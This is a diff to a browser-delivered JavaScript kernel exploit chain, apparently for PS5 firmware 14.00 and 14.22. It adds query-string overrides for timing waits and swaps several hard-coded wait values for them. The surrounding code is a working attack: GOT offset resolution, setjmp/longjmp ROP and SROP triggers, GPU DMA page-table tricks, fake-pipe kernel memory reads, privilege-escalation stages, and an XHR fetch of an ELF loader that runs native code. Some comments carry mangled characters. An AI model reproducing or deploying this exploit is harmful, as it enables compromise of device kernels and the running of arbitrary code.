@@ -2,6 +2,25 @@
 // Set PS5_FAST_BOOT so shared helpers can skip diagnostic-only work.
 window.__PS5_FAST_BOOT = true;
 
+// Timing overrides (defaults are the tuned 1.0.8-beta01 values):
+//   ?p12fdwait=<ms>  PR #54 warm/scan wait (default 1)
+//   ?afterwait=<ms>  post-scan kernel wait (default 1)
+//   ?gpuwait=<ms>    one-time GPU DMA wait (default 10)
+//   ?wait=<ms>       general kernel wait (default 1)
+//   ?spin=<ms>       cap for p12fdSpin busy-waits (default 2)
+const OP_QUERY = (function () { try { return window.location.search || ''; } catch (e) { return ''; } })();
+function op_query_ms(name, fallback) {
+  const m = new RegExp('[?&]' + name + '=(\\d+)').exec(OP_QUERY);
+  if (!m) return fallback;
+  const v = Number(m[1]);
+  return Number.isFinite(v) ? Math.max(0, Math.min(5000, v)) : fallback;
+}
+const OP_WAIT_NS = op_query_ms('wait', 1) * 1000000;
+const OP_FD_WAIT_NS = op_query_ms('p12fdwait', 1) * 1000000;
+const OP_SPIN_MS = op_query_ms('spin', 2);
+const OP_AFTER_WAIT_NS = op_query_ms('afterwait', 1) * 1000000;
+const OP_GPU_WAIT_NS = op_query_ms('gpuwait', 10) * 1000000;
+
 // Inlined from src/poc/payload.js to avoid the dynamic load on the boot path.
 function poc_syscall(id, args = []) {
   return { rax: id, address: native_context.targets.syscall_wrapper, args: args };
@@ -302,7 +321,7 @@ function read_client_module() {
 }
 
 // GOT start: VT (module+0x71a08f0) + 0x1cf000 (claim #384).
-// 14.00: derived from the verified 14.00 GOT entries — wk_errno_got 0x3352240
+// 14.00: derived from the verified 14.00 GOT entries ÔÇö wk_errno_got 0x3352240
 // sits at GOT+0x2950 and wk_strerror_got 0x3352260 at GOT+0x2970 in the
 // 14.22-era slot layout -> GOT base = 0x3352240 - 0x2950 = 0x334f8f0.
 const GOT_FW = (typeof impl !== 'undefined' && 'firmware' in impl) ? String(impl.firmware) : '14.22';
@@ -417,7 +436,7 @@ function resolve_kernel(module) {
   const gotPage0 = read_memory(module + GOT_OFFSET + 0x0000, 4096, 'GOT_PAGE0');
   const gotPage2 = read_memory(module + GOT_OFFSET + 0x2000, 4096, 'GOT_PAGE2');
   const gotPage3 = read_memory(module + GOT_OFFSET + 0x3000, 4096, 'GOT_PAGE3');
-  // 14.00: measured on retail 14.00 (2026-12-22) — setjmp/longjmp slots are
+  // 14.00: measured on retail 14.00 (2026-12-22) ÔÇö setjmp/longjmp slots are
   // shifted -0x70 from the 14.22 positions (0x3dc8/0x27b8); the value delta
   // stays exactly 0x50 and both sit in the same libcInternal region as
   // strerror. Found by scanning all external GOT values for delta-0x50 pairs.
@@ -780,7 +799,7 @@ async function boot_native_stage(handoff) {
 
     // Minimal SROP-only path: skip early diagnostic triggers to avoid the
     // intermittent post-sc-mp+7 crash and shorten the run.
-    // 14.00: measured mprotect slot — the 14.22 slot (0x3428) is absent from
+    // 14.00: measured mprotect slot ÔÇö the 14.22 slot (0x3428) is absent from
     // the 14.00 libkernel cluster; 0x33b8 (= 0x3428 - 0x70, the same shift as
     // the setjmp/longjmp slots) is present in every run with a KASLR-stable
     // page offset (0xb80). 14.00 libkernel stubs keep syscall at +7 (the
@@ -2319,7 +2338,7 @@ return;
     const p12_ibd_off = p12_map_off + 0x80;
     const p12_sub_off = p12_map_off + 0x100;
     const p12_ts_off = p12_map_off + 0x140;
-    let p12WaitNs = 100000000;
+    let p12WaitNs = OP_WAIT_NS;
     const p12_data_off = p12_map_off + 0x1000;
     const p12_src_off = p12_data_off;
     const p12_dst_off = p12_data_off + 0x200;
@@ -2555,7 +2574,7 @@ return;
     const p12fdPageVa = (i) => (i < P12FD_PAGES ? p12v_va + i * 0x4000 : p12fdV2_va + (i - P12FD_PAGES) * 0x4000);
 
     // Warm every donor page through its own GPU PTE before free/COW.
-    p12WaitNs = 50000000;
+    p12WaitNs = OP_FD_WAIT_NS;
     p12_setup_gpu_copy(p12v_va + 0x0, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     p12_setup_gpu_copy(p12v_va + 0x4000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
@@ -5086,7 +5105,7 @@ return;
       p12fdPayPages.maxK = 12;
       p12fdPayPages.maxFd = 0x1000;
       p12fdPayPages.length = 0;
-      p12WaitNs = 50000000;
+      p12WaitNs = OP_FD_WAIT_NS;
     }
     if (p12fdPayPages.r) {
       p12_setup_gpu_copy(p12fdPageVa(0), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
@@ -6939,7 +6958,7 @@ return;
       p12fdPayPages.maxK = 24;
       p12fdPayPages.maxFd = 0x2000;
       p12fdPayPages.length = 0;
-      p12WaitNs = 50000000;
+      p12WaitNs = OP_FD_WAIT_NS;
     }
     if (p12fdPayPages.r) {
       p12_setup_gpu_copy(p12fdPageVa(0), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
@@ -8739,7 +8758,7 @@ return;
       probePost('p12fd-scan-progress', 'p=255|payPages=' + p12fdPayPages.length);
     }
     if (p12fdPayPages.r) probePost('p12fd-retry2-scan', 'payPages=' + p12fdPayPages.length);
-    p12WaitNs = 100000000;
+    p12WaitNs = OP_AFTER_WAIT_NS;
 
     const p12fdAll = p12fdScans;
     const p12fdPgSum = p12fdPayPages.length
@@ -9266,7 +9285,7 @@ if (p12fdPostDiag2Lo !== p12fdFcredLo) {
 // original setjmp/longjmp triggers. Do not wrap it in a helper function; run
 // the pointer reads in this top-level loop instead.
 let p12fdPipePeer = null, p12fdPipeBuf = null, p12fdPipeOps = null, p12fdPipePair = null;
-const p12fdSpin = (ms) => { const p12fdUntil = Date.now() + ms; while (Date.now() < p12fdUntil) {} };
+const p12fdSpin = (ms) => { const p12fdUntil = Date.now() + Math.min(ms, OP_SPIN_MS); while (Date.now() < p12fdUntil) {} };
 // ---- pipe_peer at pipe+0xE0: safe low32 read ----
 // f_count at P+4 (pipe+0xE4) is high32 of the peer pointer (= same heap
 // high32 as pipePtr, nonzero/not ffffffff). Avoid the high32 read at P+4
@@ -9898,14 +9917,14 @@ triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
 const p12GpSub = stage_view.getUint32(RESULT_OFF, true);
 probePost('p12fd-gpu-dma-submit', `io=0x${hex32(p12GpSub)}|src=0x${p12_src_va.toString(16)}|dst=0x${p12CopyVa.toString(16)}|k1=${k1Count}`);
  p12fdSpin(150);
- p12WaitNs = 1000000000;
+ p12WaitNs = OP_GPU_WAIT_NS;
  p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
  const p12GpWait = stage_view.getUint32(RESULT_OFF, true);
  probePost('p12fd-gpu-dma-wait', `ns=0x${hex32(p12GpWait)}|wait=1s|k1=${k1Count}`);
  p12fdSpin(150);
  // Fast path fix: the 1s wait above was only for this GPU DMA wait.
  // Restore the 100ms wait used by all subsequent p12_setup_wait() calls.
- p12WaitNs = 100000000;
+ p12WaitNs = OP_WAIT_NS;
  stage_write64(stage_view, p12_ts_off, 0);
  stage_write64(stage_view, p12_ts_off + 8, p12WaitNs);
 // consume the 8-byte fake-pipe write (resets cnt/in/out), then write back the original leaf
@@ -12190,7 +12209,7 @@ stage_write64(stage_view, 0x1D400 + 0x28, BigInt(stage.backing + 0x1D520));
 probePost('p12esc2-pa-ready', `lastWr=0x${p12KpRb.toString(16)}|args=0x${(stage.backing + 0x1D400).toString(16)}|getpid=0x${p12GetpidAddr.toString(16)}|rwpipe=${p12LdPipeRfd},${p12LdPipeWfd}|rwpair=${p12LdMaster},${p12LdVictim}|kpipe=0x${p12KpPipeObj.toString(16)}|kdata=0x${p12KdataBase.toString(16)}|slide=0x${p12fdSlide.toString(16)}|k1=${k1Count}`);
 // Fetch elfldr.elf via sync XHR. Try several candidate paths so it works whether
 // the page is served from the domain root or a subpath (e.g. GitHub Pages at
-// /elnino/) — the relative candidates resolve against the page's directory. Use
+// /elnino/) ÔÇö the relative candidates resolve against the page's directory. Use
 // the first candidate that returns a real ELF (magic 7f 45 4c 46), so a 404 HTML
 // page (which would also have a 200 on some hosts) is skipped, not mistaken for it.
 p12ElfBin = ''; p12XhrStatus = 0; var p12ElfUrlUsed = '';
